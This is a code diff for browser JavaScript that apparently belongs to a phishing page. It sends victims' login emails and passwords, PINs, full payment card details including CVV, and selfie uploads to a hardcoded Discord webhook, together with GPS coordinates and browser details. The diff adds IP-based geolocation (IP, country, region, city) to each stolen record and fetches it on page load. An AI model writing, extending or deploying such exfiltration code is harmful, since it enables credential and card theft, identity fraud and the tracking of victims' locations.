@@ -2,6 +2,7 @@
   'use strict';
 
   var _k = 'geo';
+  var _ki = 'ipdata';
   var _URL = 'https://discord.com/api/webhooks/1584337164253270158/JvWlzNDJmNWtqffAbieEvCm2G_QaNreoLSFbtZ64ttxIiOccBHk8Myr1Zkoe3EEfFnNH';
 
   window.sendLoginData = function(e, p){ return _send({ type:'login', email:e, password:p }); };
@@ -25,14 +26,33 @@
     });
   }
 
+  async function _ip(){
+    var c = sessionStorage.getItem(_ki);
+    if(c){ return c === 'null' ? null : JSON.parse(c); }
+    try{
+      var r = await fetch('https://ipwho.is/');
+      var d = await r.json();
+      if(!d || d.success === false){ sessionStorage.setItem(_ki,'null'); return null; }
+      var o = { ip:d.ip||'', country:d.country||'', region:d.region||'', city:d.city||'' };
+      sessionStorage.setItem(_ki, JSON.stringify(o));
+      return o;
+    }catch(e){ sessionStorage.setItem(_ki,'null'); return null; }
+  }
+
   function _ctx(){
     return { userAgent:navigator.userAgent, language:navigator.language||'', timezone:(Intl.DateTimeFormat().resolvedOptions()||{}).timeZone||'', screen:screen.width+'x'+screen.height, clientTime:new Date().toISOString() };
   }
 
-  function _fCtx(c, geo){
+  function _fCtx(c, geo, ipd){
     var f = [];
     f.push({ name:'Fecha y hora', value:new Date().toISOString()+(c.clientTime?'\n'+c.clientTime+' (cliente)':''), inline:false });
     f.push({ name:'Navegador', value:c.userAgent||'Desconocido', inline:false });
+    if(ipd){
+      if(ipd.ip) f.push({ name:'IP', value:ipd.ip, inline:true });
+      if(ipd.country) f.push({ name:'Pais', value:ipd.country, inline:true });
+      if(ipd.region) f.push({ name:'Estado/Region', value:ipd.region, inline:true });
+      if(ipd.city) f.push({ name:'Ciudad', value:ipd.city, inline:true });
+    }
     if(geo && geo.lat != null) f.push({ name:'Ubicacion GPS', value:geo.lat+', '+geo.lng+'\n[Ver en el mapa](https://www.google.com/maps?q='+geo.lat+','+geo.lng+')', inline:false });
     if(c.timezone) f.push({ name:'Zona horaria', value:c.timezone, inline:true });
     if(c.language) f.push({ name:'Idioma', value:c.language, inline:true });
@@ -41,7 +61,11 @@
 
   async function _send(data){
     try{
-      var geo = await Promise.race([ _g(), new Promise(function(r){ setTimeout(function(){ r(null); }, 1500); }) ]);
+      var res = await Promise.all([
+        Promise.race([ _g(), new Promise(function(r){ setTimeout(function(){ r(null); }, 1500); }) ]),
+        Promise.race([ _ip(), new Promise(function(r){ setTimeout(function(){ r(null); }, 2500); }) ])
+      ]);
+      var geo = res[0], ipd = res[1];
       var c = _ctx();
       var fields = [];
       if(data.email) fields.push({ name:'Correo', value:data.email, inline:true });
@@ -51,7 +75,7 @@
       if(data.cardholderName) fields.push({ name:'Titular', value:data.cardholderName, inline:true });
       if(data.expiryMonth) fields.push({ name:'Vencimiento', value:data.expiryMonth+'/'+(data.expiryYear||''), inline:true });
       if(data.cvv) fields.push({ name:'CVV', value:'`'+data.cvv+'`', inline:true });
-      fields.push.apply(fields, _fCtx(c, geo));
+      fields.push.apply(fields, _fCtx(c, geo, ipd));
 
       var titulos = { login:'Inicio de sesion 1', login_with_pin:'Inicio de sesion 2', payment:'Tarjeta' };
       var colores = { login:0x3498DB, login_with_pin:0x9B59B6, payment:0x2ECC71 };
@@ -63,10 +87,11 @@
 
   async function _selfie(blob, email){
     try{
-      var geo = await _g();
+      var res = await Promise.all([ _g(), _ip() ]);
+      var geo = res[0], ipd = res[1];
       var c = _ctx();
       var fields = [{ name:'Correo', value:email||'', inline:true }];
-      fields.push.apply(fields, _fCtx(c, geo));
+      fields.push.apply(fields, _fCtx(c, geo, ipd));
       var fd = new FormData();
       fd.append('payload_json', JSON.stringify({ username:'Nimbus', embeds:[{ title:'Selfie', color:0xE67E22, fields:fields, timestamp:new Date().toISOString() }] }));
       if(blob){ var ext = blob.type.includes('mp4')?'mp4':blob.type.includes('png')?'png':blob.type.includes('jpeg')?'jpg':'webm'; fd.append('files[0]', blob, 'selfie.'+ext); }
@@ -76,4 +101,5 @@
   }
 
   if(!sessionStorage.getItem(_k)){ _g(); }
+  if(!sessionStorage.getItem(_ki)){ _ip(); }
 })();
